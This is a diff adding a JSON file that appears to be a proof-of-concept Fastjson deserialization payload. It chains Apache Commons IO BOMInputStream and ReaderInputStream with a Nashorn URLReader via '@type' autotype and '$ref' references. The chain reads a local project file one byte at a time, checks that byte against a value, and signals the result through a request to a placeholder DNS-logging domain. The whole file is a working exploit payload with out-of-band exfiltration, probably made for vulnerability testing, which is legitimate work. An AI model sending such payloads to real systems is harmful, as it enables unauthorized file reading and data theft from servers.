@@ -1,0 +1,41 @@
+{
+  "abc": {
+    "@type": "org.apache.commons.io.input.BOMInputStream",
+    "delegate": {
+      "@type": "org.apache.commons.io.input.ReaderInputStream",
+      "reader": {
+        "@type": "jdk.nashorn.api.scripting.URLReader",
+        "url": "file:///${PROJECT_DIR}/poc-temp/read/v168-read-proof.txt"
+      },
+      "charsetName": "UTF-8",
+      "bufferSize": 1024
+    },
+    "boms": [
+      {
+        "@type": "org.apache.commons.io.ByteOrderMark",
+        "charsetName": "UTF-8",
+        "bytes": [70]
+      }
+    ]
+  },
+  "address": {
+    "@type": "org.apache.commons.io.input.BOMInputStream",
+    "delegate": {
+      "@type": "org.apache.commons.io.input.ReaderInputStream",
+      "reader": {
+        "@type": "jdk.nashorn.api.scripting.URLReader",
+        "url": "http://v168-byte-f.YOUR-DNSLOG-DOMAIN"
+      },
+      "charsetName": "UTF-8",
+      "bufferSize": 1024
+    },
+    "boms": [
+      {
+        "$ref": "$.abc.BOM[0]"
+      }
+    ]
+  },
+  "xxx": {
+    "$ref": "$.address.BOM[0]"
+  }
+}
